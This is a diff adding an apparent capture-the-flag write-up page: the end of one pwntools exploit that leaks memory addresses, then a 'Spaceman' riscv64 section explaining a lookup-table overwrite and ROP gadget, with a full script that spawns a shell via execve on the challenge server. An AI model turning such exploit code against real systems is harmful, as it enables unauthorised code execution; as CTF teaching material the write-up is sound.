+<span id="cb2-93"><a href="#cb2-93" aria-hidden="true" tabindex="-1"></a>        <span class="co">#addr = stack_leak + i</span></span>
+<span id="cb2-94"><a href="#cb2-94" aria-hidden="true" tabindex="-1"></a>        addr <span class="op">=</span> (libc_argv <span class="op">&amp;</span> <span class="bn">0xfffffffffffffff8</span>) <span class="op">+</span> i</span>
+<span id="cb2-95"><a href="#cb2-95" aria-hidden="true" tabindex="-1"></a>        leak <span class="op">=</span> get_leak(p,e,addr)</span>
+<span id="cb2-96"><a href="#cb2-96" aria-hidden="true" tabindex="-1"></a>        leak <span class="op">=</span> cun.long_to_bytes(leak)</span>
+<span id="cb2-97"><a href="#cb2-97" aria-hidden="true" tabindex="-1"></a>        <span class="bu">print</span>(leak)</span>
+<span id="cb2-98"><a href="#cb2-98" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-99"><a href="#cb2-99" aria-hidden="true" tabindex="-1"></a>        val <span class="op">=</span> <span class="st">b&quot;llahc/.&quot;</span></span>
+<span id="cb2-100"><a href="#cb2-100" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-101"><a href="#cb2-101" aria-hidden="true" tabindex="-1"></a>        <span class="cf">if</span> args.REMOTE:</span>
+<span id="cb2-102"><a href="#cb2-102" aria-hidden="true" tabindex="-1"></a>            val <span class="op">=</span> <span class="st">b&quot;nur/ppa&quot;</span></span>
+<span id="cb2-103"><a href="#cb2-103" aria-hidden="true" tabindex="-1"></a>        <span class="cf">else</span>:</span>
+<span id="cb2-104"><a href="#cb2-104" aria-hidden="true" tabindex="-1"></a>            val <span class="op">=</span> <span class="st">b&quot;llahc/.&quot;</span></span>
+<span id="cb2-105"><a href="#cb2-105" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-106"><a href="#cb2-106" aria-hidden="true" tabindex="-1"></a>        <span class="bu">print</span>(<span class="ss">f&quot;Val </span><span class="sc">{</span>val<span class="sc">}</span><span class="ss"> Leak </span><span class="sc">{</span>leak<span class="sc">}</span><span class="ss"> at </span><span class="sc">{</span><span class="bu">hex</span>(addr)<span class="sc">}</span><span class="ss">&quot;</span>)</span>
+<span id="cb2-107"><a href="#cb2-107" aria-hidden="true" tabindex="-1"></a>        <span class="cf">if</span> (leak <span class="op">==</span> val):</span>
+<span id="cb2-108"><a href="#cb2-108" aria-hidden="true" tabindex="-1"></a>            stack_addr <span class="op">=</span> addr</span>
+<span id="cb2-109"><a href="#cb2-109" aria-hidden="true" tabindex="-1"></a>            log.info(<span class="ss">f&quot;found chall at </span><span class="sc">{</span><span class="bu">hex</span>(addr)<span class="sc">}</span><span class="ss">&quot;</span>)</span>
+<span id="cb2-110"><a href="#cb2-110" aria-hidden="true" tabindex="-1"></a>            <span class="cf">break</span></span>
+<span id="cb2-111"><a href="#cb2-111" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-112"><a href="#cb2-112" aria-hidden="true" tabindex="-1"></a>    start_stack <span class="op">=</span> (stack_addr <span class="op">-</span> <span class="bn">0x21000</span> <span class="op">+</span> <span class="bn">0x10</span>) <span class="op">&amp;</span> <span class="bn">0xfffffffffffff000</span></span>
+<span id="cb2-113"><a href="#cb2-113" aria-hidden="true" tabindex="-1"></a>    <span class="co">#start_stack = (stack_addr - 21000 + 0x10)</span></span>
+<span id="cb2-114"><a href="#cb2-114" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-115"><a href="#cb2-115" aria-hidden="true" tabindex="-1"></a>    <span class="co">#vvar_addr = (stack_addr + 0x9000) &amp; 0xfffffffffffff000</span></span>
+<span id="cb2-116"><a href="#cb2-116" aria-hidden="true" tabindex="-1"></a>    vvar_addr <span class="op">=</span> vdso_ptr <span class="op">-</span> <span class="bn">0x4000</span></span>
+<span id="cb2-117"><a href="#cb2-117" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-118"><a href="#cb2-118" aria-hidden="true" tabindex="-1"></a>    log.info(<span class="ss">f&quot;Leaked beggining of stack </span><span class="sc">{</span><span class="bu">hex</span>(start_stack)<span class="sc">}</span><span class="ss">&quot;</span>)</span>
+<span id="cb2-119"><a href="#cb2-119" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-120"><a href="#cb2-120" aria-hidden="true" tabindex="-1"></a>    sl(p,<span class="bu">str</span>(<span class="dv">0</span>))</span>
+<span id="cb2-121"><a href="#cb2-121" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-122"><a href="#cb2-122" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;Back home? Hopefully the king will be pleased...&quot;</span>)</span>
+<span id="cb2-123"><a href="#cb2-123" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-124"><a href="#cb2-124" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-125"><a href="#cb2-125" aria-hidden="true" tabindex="-1"></a>    sleep(<span class="dv">6</span>)</span>
+<span id="cb2-126"><a href="#cb2-126" aria-hidden="true" tabindex="-1"></a>    ru(p,<span class="st">b&quot;While I am impressed with these riches.. you still must prove you sailed the world.&quot;</span>)</span>
+<span id="cb2-127"><a href="#cb2-127" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-128"><a href="#cb2-128" aria-hidden="true" tabindex="-1"></a>    <span class="co"># Base</span></span>
+<span id="cb2-129"><a href="#cb2-129" aria-hidden="true" tabindex="-1"></a>    <span class="cf">if</span> args.REMOTE:</span>
+<span id="cb2-130"><a href="#cb2-130" aria-hidden="true" tabindex="-1"></a>        answer(p,e,<span class="dv">4194304</span>)</span>
+<span id="cb2-131"><a href="#cb2-131" aria-hidden="true" tabindex="-1"></a>    <span class="cf">else</span>:</span>
+<span id="cb2-132"><a href="#cb2-132" aria-hidden="true" tabindex="-1"></a>        answer(p,e,e.address)</span>
+<span id="cb2-133"><a href="#cb2-133" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-134"><a href="#cb2-134" aria-hidden="true" tabindex="-1"></a>    answer(p,e,heap_leak)</span>
+<span id="cb2-135"><a href="#cb2-135" aria-hidden="true" tabindex="-1"></a>    answer(p,e,l.address)</span>
+<span id="cb2-136"><a href="#cb2-136" aria-hidden="true" tabindex="-1"></a>    answer(p,e,ld.address)</span>
+<span id="cb2-137"><a href="#cb2-137" aria-hidden="true" tabindex="-1"></a>    answer(p,e,start_stack)</span>
+<span id="cb2-138"><a href="#cb2-138" aria-hidden="true" tabindex="-1"></a>    answer(p,e,vvar_addr)</span>
+<span id="cb2-139"><a href="#cb2-139" aria-hidden="true" tabindex="-1"></a>    answer(p,e,vdso_ptr)</span>
+<span id="cb2-140"><a href="#cb2-140" aria-hidden="true" tabindex="-1"></a>    answer(p,e,<span class="bn">0xffffffffff600000</span>)</span>
+<span id="cb2-141"><a href="#cb2-141" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-142"><a href="#cb2-142" aria-hidden="true" tabindex="-1"></a>    p.interactive()</span>
+<span id="cb2-143"><a href="#cb2-143" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-144"><a href="#cb2-144" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-145"><a href="#cb2-145" aria-hidden="true" tabindex="-1"></a><span class="cf">if</span> <span class="va">__name__</span><span class="op">==</span><span class="st">&quot;__main__&quot;</span>:</span>
+<span id="cb2-146"><a href="#cb2-146" aria-hidden="true" tabindex="-1"></a>    <span class="bu">file</span> <span class="op">=</span> args.BIN</span>
+<span id="cb2-147"><a href="#cb2-147" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-148"><a href="#cb2-148" aria-hidden="true" tabindex="-1"></a>    p <span class="op">=</span> start(<span class="bu">file</span>)</span>
+<span id="cb2-149"><a href="#cb2-149" aria-hidden="true" tabindex="-1"></a>    e <span class="op">=</span> context.binary <span class="op">=</span> ELF(<span class="bu">file</span>)</span>
+<span id="cb2-150"><a href="#cb2-150" aria-hidden="true" tabindex="-1"></a>    l <span class="op">=</span> ELF(<span class="st">&quot;./libc.so.6&quot;</span>)</span>
+<span id="cb2-151"><a href="#cb2-151" aria-hidden="true" tabindex="-1"></a>    ld <span class="op">=</span> ELF(<span class="st">&quot;./ld-2.35.so&quot;</span>)</span>
+<span id="cb2-152"><a href="#cb2-152" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-153"><a href="#cb2-153" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb2-154"><a href="#cb2-154" aria-hidden="true" tabindex="-1"></a>    exploit(p,e,l,ld)</span></code></pre></div>
+<h2 id="spaceman">Spaceman</h2>
+<p>This challenge is a riscv64 challenge that is statically linked and
+has no PIE. We are able to give the program the name of the command, and
+then it will call a lookup table to call the function for that specific
+command.</p>
+<p>When we are prompted to get a command we have a 0x10 byte overwrite
+of the lookup table. This will allow us to overwrite the command name
+and the command function.</p>
+<h3 id="function-table-primitive">Function Table Primitive</h3>
+<p>This is our first primitive that we found. The restrictions for this
+is that when we overwrite a function a0 = 0, a1 = (cmd), a2 =
+len(cmd).</p>
+<p>CMD_BUF</p>
+<p>CMD_PTR -&gt; <q>help</q> | CMD_FUNC</p>
+<p>Our first goal is to read into writable data. To do this, we need
+four nested pointers as shown below</p>
+<blockquote>
+<p>0x8a488 =&gt; 0x8a2b8 =&gt; 0x8a518 =&gt; writeable mem pp_addr -&gt;
+p_addr -&gt; writeable_ptr -&gt; writeable mem</p>
+</blockquote>
+<p>We need the pp_addr in order to change our writable ptr, and we need
+the p_addr in order to use our writable data.</p>
+<p>So we created a function to read in data into the writable section of
+memory that we found. We did this by calling read(0, writable_addr,
+len(writable_addr)) which will read in three bytes at a time, and then
+calling read(0, p_addr, len(writeable_addr)) to increment the pointer to
+the writable address by three.</p>
+<p>We then called openat, using the same restrictions as before.
+However, we got stuck after this because there weren’t any other
+functions that we could use with these restrictions.</p>
+<h3 id="roping-in-riscv64">ROPing in RISCV64</h3>
+<p>That’s when we realized that there was another primitive. When
+inputing our username, we are given 0x30 bytes, and when starting a rop
+chain. What is next in the stack is our username buffer.</p>
+<p>Therefore, we decided to pivot and try to find a rop gadget. We
+didn’t end up finding one before the ctf ended, mainly because we were
+only looking for gadgets that had ld ra, (sp), jalr ra.</p>
+<p>At the end of the ctf, we realized that there was this gadget that
+sets almost every register.</p>
+<p>Our initial plan was to call sys_sendfile to send the flag fd to
+stdout. But an sys_execve would work better here.</p>
+<pre><code>0002c3ba  03370900   ld      a4, 0x0(s2)
+0002c3be  a268       ld      a7, 0x8(sp) {var_b8_1}
+0002c3c0  4266       ld      a2, 0x10(sp) {var_b0_1}
+0002c3c2  a275       ld      a1, 0x28(sp) {var_98_1}
+0002c3c4  0275       ld      a0, 0x20(sp) {var_a0_1}
+0002c3c6  6263       ld      t1, 0x18(sp) {var_a8_1}
+0002c3c8  bae4       sd      a4, 0x48(sp) {var_78}
+0002c3ca  d287       mv      a5, s4
+0002c3cc  0148       li      a6, 0x0
+0002c3ce  0147       li      a4, 0x0
+0002c3d0  a286       mv      a3, s0
+0002c3d2  0293       jalr    t1</code></pre>
+<p>The final exploit script is below which reads in <q>/bin/sh</q> and
+then calls execve</p>
+<div class="sourceCode" id="cb4"><pre
+class="sourceCode python"><code class="sourceCode python"><span id="cb4-1"><a href="#cb4-1" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-2"><a href="#cb4-2" aria-hidden="true" tabindex="-1"></a><span class="co">#! /usr/bin/python</span></span>
+<span id="cb4-3"><a href="#cb4-3" aria-hidden="true" tabindex="-1"></a><span class="im">from</span> pwn <span class="im">import</span> <span class="op">*</span></span>
+<span id="cb4-4"><a href="#cb4-4" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-5"><a href="#cb4-5" aria-hidden="true" tabindex="-1"></a>context.update(</span>
+<span id="cb4-6"><a href="#cb4-6" aria-hidden="true" tabindex="-1"></a>        arch<span class="op">=</span><span class="st">&quot;amd64&quot;</span>,</span>
+<span id="cb4-7"><a href="#cb4-7" aria-hidden="true" tabindex="-1"></a>        endian<span class="op">=</span><span class="st">&quot;little&quot;</span>,</span>
+<span id="cb4-8"><a href="#cb4-8" aria-hidden="true" tabindex="-1"></a>        log_level<span class="op">=</span><span class="st">&quot;debug&quot;</span>,</span>
+<span id="cb4-9"><a href="#cb4-9" aria-hidden="true" tabindex="-1"></a>        os<span class="op">=</span><span class="st">&quot;linux&quot;</span>,</span>
+<span id="cb4-10"><a href="#cb4-10" aria-hidden="true" tabindex="-1"></a>        terminal<span class="op">=</span>[<span class="st">&quot;alacritty&quot;</span>, <span class="st">&quot;-e&quot;</span>]</span>
+<span id="cb4-11"><a href="#cb4-11" aria-hidden="true" tabindex="-1"></a>)</span>
+<span id="cb4-12"><a href="#cb4-12" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-13"><a href="#cb4-13" aria-hidden="true" tabindex="-1"></a>to <span class="op">=</span> <span class="dv">2</span></span>
+<span id="cb4-14"><a href="#cb4-14" aria-hidden="true" tabindex="-1"></a>ru <span class="op">=</span> <span class="kw">lambda</span> p,s: p.recvuntil(s, timeout<span class="op">=</span>to)</span>
+<span id="cb4-15"><a href="#cb4-15" aria-hidden="true" tabindex="-1"></a>rl <span class="op">=</span> <span class="kw">lambda</span> p: p.recvline()</span>
+<span id="cb4-16"><a href="#cb4-16" aria-hidden="true" tabindex="-1"></a>sla <span class="op">=</span> <span class="kw">lambda</span> p,a,b: p.sendlineafter(a, b, timeout<span class="op">=</span>to)</span>
+<span id="cb4-17"><a href="#cb4-17" aria-hidden="true" tabindex="-1"></a>sl <span class="op">=</span> <span class="kw">lambda</span> p,a: p.sendline(a)</span>
+<span id="cb4-18"><a href="#cb4-18" aria-hidden="true" tabindex="-1"></a>up <span class="op">=</span> <span class="kw">lambda</span> b: <span class="bu">int</span>.from_bytes(b, byteorder<span class="op">=</span><span class="st">&quot;little&quot;</span>)</span>
+<span id="cb4-19"><a href="#cb4-19" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-20"><a href="#cb4-20" aria-hidden="true" tabindex="-1"></a>SERVICE <span class="op">=</span> <span class="st">&quot;challs.pwnoh.io&quot;</span></span>
+<span id="cb4-21"><a href="#cb4-21" aria-hidden="true" tabindex="-1"></a>PORT <span class="op">=</span> <span class="dv">13372</span></span>
+<span id="cb4-22"><a href="#cb4-22" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-23"><a href="#cb4-23" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> start(binary):</span>
+<span id="cb4-24"><a href="#cb4-24" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-25"><a href="#cb4-25" aria-hidden="true" tabindex="-1"></a>    gs <span class="op">=</span> <span class="st">&#39;&#39;&#39;</span></span>
+<span id="cb4-26"><a href="#cb4-26" aria-hidden="true" tabindex="-1"></a><span class="st">        set context-sections stack regs disasm</span></span>
+<span id="cb4-27"><a href="#cb4-27" aria-hidden="true" tabindex="-1"></a><span class="st">        set show-compact-regs on</span></span>
+<span id="cb4-28"><a href="#cb4-28" aria-hidden="true" tabindex="-1"></a><span class="st">        set resolve-heap-via-heuristic on</span></span>
+<span id="cb4-29"><a href="#cb4-29" aria-hidden="true" tabindex="-1"></a><span class="st">        set follow-fork-mode parent</span></span>
+<span id="cb4-30"><a href="#cb4-30" aria-hidden="true" tabindex="-1"></a><span class="st">        set architecture riscv:rv64</span></span>
+<span id="cb4-31"><a href="#cb4-31" aria-hidden="true" tabindex="-1"></a><span class="st">        target remote localhost:1234</span></span>
+<span id="cb4-32"><a href="#cb4-32" aria-hidden="true" tabindex="-1"></a><span class="st">    &#39;&#39;&#39;</span></span>
+<span id="cb4-33"><a href="#cb4-33" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-34"><a href="#cb4-34" aria-hidden="true" tabindex="-1"></a>    <span class="cf">if</span> args.GDB:</span>
+<span id="cb4-35"><a href="#cb4-35" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> process([<span class="st">&#39;qemu-riscv64&#39;</span>, <span class="st">&#39;-g&#39;</span>, <span class="st">&#39;1234&#39;</span>, <span class="st">&#39;spaceman&#39;</span>], level<span class="op">=</span><span class="st">&#39;error&#39;</span>)</span>
+<span id="cb4-36"><a href="#cb4-36" aria-hidden="true" tabindex="-1"></a>    <span class="cf">elif</span> args.REMOTE:</span>
+<span id="cb4-37"><a href="#cb4-37" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> remote(SERVICE,PORT)</span>
+<span id="cb4-38"><a href="#cb4-38" aria-hidden="true" tabindex="-1"></a>    <span class="cf">else</span>:</span>
+<span id="cb4-39"><a href="#cb4-39" aria-hidden="true" tabindex="-1"></a>        <span class="cf">return</span> process(binary)</span>
+<span id="cb4-40"><a href="#cb4-40" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-41"><a href="#cb4-41" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-42"><a href="#cb4-42" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> write_three_bytes(io, p_addr, addr, data):</span>
+<span id="cb4-43"><a href="#cb4-43" aria-hidden="true" tabindex="-1"></a>    payload <span class="op">=</span> <span class="st">b&quot;A&quot;</span><span class="op">*</span><span class="bn">0x10</span> <span class="op">+</span> p64(p_addr)</span>
+<span id="cb4-44"><a href="#cb4-44" aria-hidden="true" tabindex="-1"></a>    payload <span class="op">+=</span> p64(e.sym[<span class="st">&quot;read&quot;</span>]) <span class="co"># make look up table point to anywhere</span></span>
+<span id="cb4-45"><a href="#cb4-45" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-46"><a href="#cb4-46" aria-hidden="true" tabindex="-1"></a>    sla(io, <span class="st">b&quot;COMMAND&gt;&quot;</span>, payload)</span>
+<span id="cb4-47"><a href="#cb4-47" aria-hidden="true" tabindex="-1"></a>    sla(io, <span class="st">b&quot;COMMAND&gt;&quot;</span>, p64(addr))</span>
+<span id="cb4-48"><a href="#cb4-48" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-49"><a href="#cb4-49" aria-hidden="true" tabindex="-1"></a>    sl(io, data)</span>
+<span id="cb4-50"><a href="#cb4-50" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-51"><a href="#cb4-51" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> write_data(io, pp_addr, p_addr, addr, data):</span>
+<span id="cb4-52"><a href="#cb4-52" aria-hidden="true" tabindex="-1"></a>    data <span class="op">=</span> <span class="st">b&quot;AAA</span><span class="ch">\x00\x00</span><span class="st">&quot;</span> <span class="op">+</span> data</span>
+<span id="cb4-53"><a href="#cb4-53" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-54"><a href="#cb4-54" aria-hidden="true" tabindex="-1"></a>    <span class="cf">for</span> i <span class="kw">in</span> <span class="bu">range</span>(<span class="bu">int</span>(<span class="bu">len</span>(data) <span class="op">/</span> <span class="dv">3</span>)):</span>
+<span id="cb4-55"><a href="#cb4-55" aria-hidden="true" tabindex="-1"></a>        <span class="bu">print</span>(data[i <span class="op">*</span> <span class="dv">3</span>: i <span class="op">*</span> <span class="dv">3</span> <span class="op">+</span> <span class="dv">3</span>])</span>
+<span id="cb4-56"><a href="#cb4-56" aria-hidden="true" tabindex="-1"></a>        <span class="co"># write three bytes at writable data</span></span>
+<span id="cb4-57"><a href="#cb4-57" aria-hidden="true" tabindex="-1"></a>        write_three_bytes(io, p_addr, addr, data[i <span class="op">*</span> <span class="dv">3</span>: i <span class="op">*</span> <span class="dv">3</span> <span class="op">+</span> <span class="dv">4</span>])</span>
+<span id="cb4-58"><a href="#cb4-58" aria-hidden="true" tabindex="-1"></a>        addr <span class="op">+=</span> <span class="dv">3</span></span>
+<span id="cb4-59"><a href="#cb4-59" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-60"><a href="#cb4-60" aria-hidden="true" tabindex="-1"></a>        <span class="co"># increase addr by 3 </span></span>
+<span id="cb4-61"><a href="#cb4-61" aria-hidden="true" tabindex="-1"></a>        write_three_bytes(io, pp_addr, p_addr, p32(addr))</span>
+<span id="cb4-62"><a href="#cb4-62" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-63"><a href="#cb4-63" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-64"><a href="#cb4-64" aria-hidden="true" tabindex="-1"></a><span class="co"># Calls func with func(0, addr, 3)</span></span>
+<span id="cb4-65"><a href="#cb4-65" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> call_func(io, p_addr, addr, func):</span>
+<span id="cb4-66"><a href="#cb4-66" aria-hidden="true" tabindex="-1"></a>    payload <span class="op">=</span> <span class="st">b&quot;A&quot;</span><span class="op">*</span><span class="bn">0x10</span> <span class="op">+</span> p64(p_addr)</span>
+<span id="cb4-67"><a href="#cb4-67" aria-hidden="true" tabindex="-1"></a>    payload <span class="op">+=</span> p64(func) </span>
+<span id="cb4-68"><a href="#cb4-68" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-69"><a href="#cb4-69" aria-hidden="true" tabindex="-1"></a>    sla(io, <span class="st">b&quot;COMMAND&gt;&quot;</span>, payload)</span>
+<span id="cb4-70"><a href="#cb4-70" aria-hidden="true" tabindex="-1"></a>    sla(io, <span class="st">b&quot;COMMAND&gt;&quot;</span>, p64(addr))</span>
+<span id="cb4-71"><a href="#cb4-71" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-72"><a href="#cb4-72" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-73"><a href="#cb4-73" aria-hidden="true" tabindex="-1"></a><span class="kw">def</span> exploit(io,e):</span>
+<span id="cb4-74"><a href="#cb4-74" aria-hidden="true" tabindex="-1"></a>    sleep(<span class="dv">5</span>)</span>
+<span id="cb4-75"><a href="#cb4-75" aria-hidden="true" tabindex="-1"></a>    <span class="co"># 0x8a488 =&gt; 0x8a2b8 =&gt; 0x8a518 =&gt; writeable mem</span></span>
+<span id="cb4-76"><a href="#cb4-76" aria-hidden="true" tabindex="-1"></a>    <span class="co"># pp_addr -&gt; p_addr -&gt; writeable_ptr -&gt; writeable mem</span></span>
+<span id="cb4-77"><a href="#cb4-77" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-78"><a href="#cb4-78" aria-hidden="true" tabindex="-1"></a>    flag_fd <span class="op">=</span> <span class="dv">5</span></span>
+<span id="cb4-79"><a href="#cb4-79" aria-hidden="true" tabindex="-1"></a>    p_addr <span class="op">=</span> <span class="bn">0x8a2b8</span></span>
+<span id="cb4-80"><a href="#cb4-80" aria-hidden="true" tabindex="-1"></a>    pp_addr <span class="op">=</span> <span class="bn">0x8a488</span></span>
+<span id="cb4-81"><a href="#cb4-81" aria-hidden="true" tabindex="-1"></a>    writable_addr <span class="op">=</span> <span class="bn">0x8a510</span></span>
+<span id="cb4-82"><a href="#cb4-82" aria-hidden="true" tabindex="-1"></a>    gadget <span class="op">=</span> <span class="bn">0x2c3be</span></span>
+<span id="cb4-83"><a href="#cb4-83" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-84"><a href="#cb4-84" aria-hidden="true" tabindex="-1"></a>    ecall_num <span class="op">=</span> p64(<span class="bn">0xdd</span>) <span class="co"># execve 221</span></span>
+<span id="cb4-85"><a href="#cb4-85" aria-hidden="true" tabindex="-1"></a>    third_arg <span class="op">=</span> p64(<span class="dv">0</span>)</span>
+<span id="cb4-86"><a href="#cb4-86" aria-hidden="true" tabindex="-1"></a>    ecall <span class="op">=</span> p64(<span class="bn">0x1d8ac</span>) <span class="co"># ecall; ret gadget</span></span>
+<span id="cb4-87"><a href="#cb4-87" aria-hidden="true" tabindex="-1"></a>    first_arg <span class="op">=</span> p64(writable_addr<span class="op">+</span><span class="bn">0x10</span>) <span class="co"># ptr to &quot;/bin/sh&quot;</span></span>
+<span id="cb4-88"><a href="#cb4-88" aria-hidden="true" tabindex="-1"></a>    second_arg <span class="op">=</span> p64(<span class="dv">0</span>)</span>
+<span id="cb4-89"><a href="#cb4-89" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-90"><a href="#cb4-90" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">=</span> <span class="st">b&quot;A&quot;</span> <span class="op">*</span> <span class="dv">8</span></span>
+<span id="cb4-91"><a href="#cb4-91" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">+=</span> ecall_num <span class="op">+</span> third_arg</span>
+<span id="cb4-92"><a href="#cb4-92" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">+=</span> ecall <span class="op">+</span> first_arg</span>
+<span id="cb4-93"><a href="#cb4-93" aria-hidden="true" tabindex="-1"></a>    chain <span class="op">+=</span> second_arg</span>
+<span id="cb4-94"><a href="#cb4-94" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-95"><a href="#cb4-95" aria-hidden="true" tabindex="-1"></a>    sla(io, <span class="st">b&quot;LOGIN: &quot;</span>, chain)</span>
+<span id="cb4-96"><a href="#cb4-96" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-97"><a href="#cb4-97" aria-hidden="true" tabindex="-1"></a>    <span class="co">#data = b&quot;/app/flag.txt&quot;</span></span>
+<span id="cb4-98"><a href="#cb4-98" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-99"><a href="#cb4-99" aria-hidden="true" tabindex="-1"></a>    data <span class="op">=</span> <span class="st">b&quot;/bin/sh</span><span class="ch">\x00\x00</span><span class="st">&quot;</span></span>
+<span id="cb4-100"><a href="#cb4-100" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-101"><a href="#cb4-101" aria-hidden="true" tabindex="-1"></a>    <span class="co"># write /bin/sh</span></span>
+<span id="cb4-102"><a href="#cb4-102" aria-hidden="true" tabindex="-1"></a>    write_data(io, pp_addr, p_addr, writable_addr<span class="op">+</span><span class="bn">0xb</span>, data)</span>
+<span id="cb4-103"><a href="#cb4-103" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-104"><a href="#cb4-104" aria-hidden="true" tabindex="-1"></a>    <span class="co"># set ptr back to beginning of writeable data</span></span>
+<span id="cb4-105"><a href="#cb4-105" aria-hidden="true" tabindex="-1"></a>    write_three_bytes(io, pp_addr, p_addr, p32(writable_addr<span class="op">+</span><span class="bn">0x10</span>))</span>
+<span id="cb4-106"><a href="#cb4-106" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-107"><a href="#cb4-107" aria-hidden="true" tabindex="-1"></a>    <span class="co">#call_func(io,p_addr,writeable_addr,e.sym[&quot;openat&quot;]) </span></span>
+<span id="cb4-108"><a href="#cb4-108" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-109"><a href="#cb4-109" aria-hidden="true" tabindex="-1"></a>    <span class="co"># write ROP</span></span>
+<span id="cb4-110"><a href="#cb4-110" aria-hidden="true" tabindex="-1"></a>    write_three_bytes(io, pp_addr, p_addr, p32(writable_addr))</span>
+<span id="cb4-111"><a href="#cb4-111" aria-hidden="true" tabindex="-1"></a>    write_data(io, pp_addr, p_addr, writable_addr <span class="op">-</span> <span class="dv">5</span>, p64(<span class="bn">0x5</span>))</span>
+<span id="cb4-112"><a href="#cb4-112" aria-hidden="true" tabindex="-1"></a>    write_three_bytes(io, pp_addr, p_addr, p32(writable_addr))</span>
+<span id="cb4-113"><a href="#cb4-113" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-114"><a href="#cb4-114" aria-hidden="true" tabindex="-1"></a>    payload <span class="op">=</span> <span class="st">b&quot;A&quot;</span><span class="op">*</span><span class="bn">0x10</span> <span class="op">+</span> p64(p_addr)</span>
+<span id="cb4-115"><a href="#cb4-115" aria-hidden="true" tabindex="-1"></a>    payload <span class="op">+=</span> p64(gadget)</span>
+<span id="cb4-116"><a href="#cb4-116" aria-hidden="true" tabindex="-1"></a>    sla(io, <span class="st">b&quot;COMMAND&gt;&quot;</span>, payload)</span>
+<span id="cb4-117"><a href="#cb4-117" aria-hidden="true" tabindex="-1"></a>    sla(io, <span class="st">b&quot;COMMAND&gt;&quot;</span>, p64(writable_addr))</span>
+<span id="cb4-118"><a href="#cb4-118" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-119"><a href="#cb4-119" aria-hidden="true" tabindex="-1"></a>    io.interactive()</span>
+<span id="cb4-120"><a href="#cb4-120" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-121"><a href="#cb4-121" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-122"><a href="#cb4-122" aria-hidden="true" tabindex="-1"></a><span class="cf">if</span> <span class="va">__name__</span><span class="op">==</span><span class="st">&quot;__main__&quot;</span>:</span>
+<span id="cb4-123"><a href="#cb4-123" aria-hidden="true" tabindex="-1"></a>    <span class="bu">file</span> <span class="op">=</span> args.BIN</span>
+<span id="cb4-124"><a href="#cb4-124" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-125"><a href="#cb4-125" aria-hidden="true" tabindex="-1"></a>    p <span class="op">=</span> start(<span class="bu">file</span>)</span>
+<span id="cb4-126"><a href="#cb4-126" aria-hidden="true" tabindex="-1"></a>    e <span class="op">=</span> context.binary <span class="op">=</span> ELF(<span class="bu">file</span>)</span>
+<span id="cb4-127"><a href="#cb4-127" aria-hidden="true" tabindex="-1"></a>    <span class="co">#l = ELF(&quot;./libc.so.6&quot;)</span></span>
+<span id="cb4-128"><a href="#cb4-128" aria-hidden="true" tabindex="-1"></a></span>
+<span id="cb4-129"><a href="#cb4-129" aria-hidden="true" tabindex="-1"></a>    exploit(p,e)</span></code></pre></div>
